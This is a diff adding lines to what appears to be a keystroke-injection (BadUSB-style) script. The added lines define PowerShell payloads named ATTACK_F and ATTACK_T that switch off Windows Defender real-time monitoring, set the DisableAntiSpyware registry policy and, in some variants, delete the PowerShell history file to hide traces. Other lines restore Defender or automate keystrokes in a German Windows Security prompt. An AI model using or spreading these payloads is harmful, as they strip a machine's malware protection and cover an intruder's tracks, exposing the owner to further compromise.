@@ -1,0 +1,7 @@
+DEFINE ATTACK_F Set-MpPreference -DisableRealtimeMonitoring $true; New-ItemProperty -Path "HKLM:\SOFTWARE\Policies\Microsoft\Windows Defender" -Name DisableAntiSpyware -Value 1 -PropertyType DWORD -Force; exit;
+DEFINE ATTACK_T Set-MpPreference -DisableRealtimeMonitoring $true; New-ItemProperty -Path "HKLM:\SOFTWARE\Policies\Microsoft\Windows Defender" -Name DisableAntiSpyware -Value 1 -PropertyType DWORD -Force; Remove-Item (Get-PSReadlineOption).HistorySavePath; exit;
+DEFINE ATTACK_R Set-MpPreference -DisableRealtimeMonitoring $false; New-ItemProperty -Path "HKLM:\SOFTWARE\Policies\Microsoft\Windows Defender" -Name DisableAntiSpyware -Value 0 -PropertyType DWORD -Force; exit;
+DEFINE ATTACK_RC Set-MpPreference -DisableRealtimeMonitoring $false; New-ItemProperty -Path "HKLM:\SOFTWARE\Policies\Microsoft\Windows Defender" -Name DisableAntiSpyware -Value 0 -PropertyType DWORD -Force; Remove-Item (Get-PSReadlineOption).HistorySavePath; exit;
+DEFINE TERM_WIN_SEC_CENTER Windows-Sicherheit
+ALT j
+IF ($clean == TRUE) THEN
